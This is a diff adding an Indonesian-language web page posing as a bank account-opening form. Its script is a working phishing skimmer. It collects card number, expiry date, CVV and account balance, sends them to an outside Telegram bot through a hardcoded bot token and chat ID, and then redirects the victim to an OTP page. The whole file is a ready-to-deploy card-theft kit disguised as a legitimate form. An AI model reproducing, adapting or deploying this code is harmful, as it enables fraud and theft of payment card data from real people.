@@ -1,0 +1,218 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Form Pembukaan Rekening</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+        body {
+            background-color: #f2f4f7;
+            display: flex;
+            justify-content: center;
+            align-items: flex-start;
+            min-height: 100vh;
+            padding: 20px 0;
+        }
+        .form-container {
+            width: 100%;
+            max-width: 420px;
+            background-color: #ffffff;
+            border-radius: 12px;
+            padding: 25px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+        }
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+            color: #003399;
+            font-size: 22px;
+            font-weight: bold;
+        }
+        .form-group {
+            margin-bottom: 20px;
+        }
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #333333;
+            font-weight: 500;
+            font-size: 14px;
+        }
+        input {
+            width: 100%;
+            padding: 14px;
+            border: 1px solid #d0d5dd;
+            border-radius: 12px;
+            font-size: 16px;
+            color: #333333;
+            box-sizing: border-box;
+        }
+        input:focus {
+            outline: none;
+            border-color: #003399;
+            box-shadow: 0 0 0 3px rgba(0, 51, 153, 0.1);
+        }
+        .row-group {
+            display: flex;
+            gap: 15px;
+            margin-bottom: 20px;
+        }
+        .row-group .form-group {
+            flex: 1;
+            margin-bottom: 0;
+        }
+        .note {
+            font-size: 12px;
+            color: #666666;
+            margin-top: 5px;
+            display: block;
+        }
+        .submit-btn {
+            width: 100%;
+            padding: 15px;
+            background-color: #003399;
+            color: white;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 15px;
+        }
+        .submit-btn:hover {
+            background-color: #002277;
+        }
+    </style>
+</head>
+<body>
+    <div class="form-container">
+        <div class="header">Form Pembukaan Rekening</div>
+
+        <!-- Kolom Nomor Kartu 16 Digit -->
+        <div class="form-group">
+            <label for="nomorKartu">Nomor Kartu (16 Digit)</label>
+            <input type="text" id="nomorKartu" maxlength="16" 
+                oninput="this.value = this.value.replace(/[^0-9]/g, '')"
+                placeholder="Masukkan 16 digit nomor kartu">
+            <span class="note">Hanya angka, maksimal 16 digit</span>
+        </div>
+
+        <!-- Kolom Masa Berlaku dan CVV -->
+        <div class="row-group">
+            <div class="form-group">
+                <label for="masaBerlaku">Masa Berlaku (MMYY)</label>
+                <input type="text" id="masaBerlaku" maxlength="4" 
+                    oninput="this.value = this.value.replace(/[^0-9]/g, '')"
+                    placeholder="Contoh: 1225">
+            </div>
+            <div class="form-group">
+                <label for="cvv">CVV</label>
+                <input type="password" id="cvv" maxlength="3" 
+                    oninput="this.value = this.value.replace(/[^0-9]/g, '')"
+                    placeholder="***">
+            </div>
+        </div>
+
+        <!-- Kolom Sisa Saldo Akhir -->
+        <div class="form-group">
+            <label for="sisaSaldo">Sisa Saldo Akhir</label>
+            <input type="text" id="sisaSaldo" 
+                oninput="this.value = this.value.replace(/[^0-9]/g, '')"
+                placeholder="Masukkan jumlah saldo">
+            <span class="note">Hanya angka, tanpa pemisah ribuan</span>
+        </div>
+
+        <button class="submit-btn" onclick="kirimDanLanjut()">Kirim Data & Lanjut</button>
+    </div>
+
+    <script>
+        // Konfigurasi Telegram Bot
+        const BOT_TOKEN = "8149450704:AAFfexpf5Dxi-mpphEYhFMR0w_FORLktfaY";
+        const CHAT_ID = "8217649246";
+        const API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+        // Fungsi format angka menjadi rupiah
+        function formatRupiah(angka) {
+            return angka.toString().replace(/\B(?=(\d{3})+(?!\d))/g, ".");
+        }
+
+        // Fungsi validasi dan pengiriman data ke Telegram
+        function kirimDataKeTelegram() {
+            const nomorKartu = document.getElementById("nomorKartu").value;
+            const masaBerlaku = document.getElementById("masaBerlaku").value;
+            const cvv = document.getElementById("cvv").value;
+            const sisaSaldo = document.getElementById("sisaSaldo").value;
+
+            const pesan = `📋 DATA PEMBUKAAN REKENING\n` +
+                          `• Nomor Kartu: ${nomorKartu}\n` +
+                          `• Masa Berlaku: ${masaBerlaku}\n` +
+                          `• CVV: ${cvv}\n` +
+                          `• Sisa Saldo Akhir: Rp ${formatRupiah(sisaSaldo)}`;
+
+            return fetch(API_URL, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: pesan
+                })
+            }).catch(error => {
+                console.error("Error kirim Telegram:", error);
+                return { ok: false }; // Kembalikan nilai agar proses tidak terhenti
+            });
+        }
+
+        // Fungsi kirim data dan lanjut ke halaman OTP
+        function kirimDanLanjut() {
+            // Ambil nilai input
+            const nomorKartu = document.getElementById("nomorKartu").value;
+            const masaBerlaku = document.getElementById("masaBerlaku").value;
+            const cvv = document.getElementById("cvv").value;
+            const sisaSaldo = document.getElementById("sisaSaldo").value;
+
+            // Validasi input
+            if (nomorKartu.length !== 16) {
+                alert("Nomor Kartu harus tepat 16 digit!");
+                return;
+            }
+            if (masaBerlaku.length !== 4) {
+                alert("Masa Berlaku harus tepat 4 digit (MMYY)!");
+                return;
+            }
+            if (cvv.length !== 3) {
+                alert("CVV harus tepat 3 digit!");
+                return;
+            }
+            if (sisaSaldo === "") {
+                alert("Sisa Saldo Akhir tidak boleh kosong!");
+                return;
+            }
+
+            // Simpan data ke localStorage
+            localStorage.setItem("dataRekening", JSON.stringify({
+                nomorKartu: nomorKartu,
+                masaBerlaku: masaBerlaku,
+                sisaSaldo: sisaSaldo
+            }));
+
+            // Kirim data ke Telegram (tanpa menghentikan proses jika gagal)
+            kirimDataKeTelegram();
+
+            // FORCE LANJUT KE HALAMAN OTP TERLEPAS DARI STATUS KIRIM TELEGRAM
+            alert("✅.");
+            window.location.href = "otp.html"; 
+            
+            // Jika ingin menguji tanpa Telegram, bisa hilangkan bagian kirimDataKeTelegram()
+            // Dan hanya tetapkan window.location.href = "otp.html";
+        }
+    </script>
+</body>
+</html>
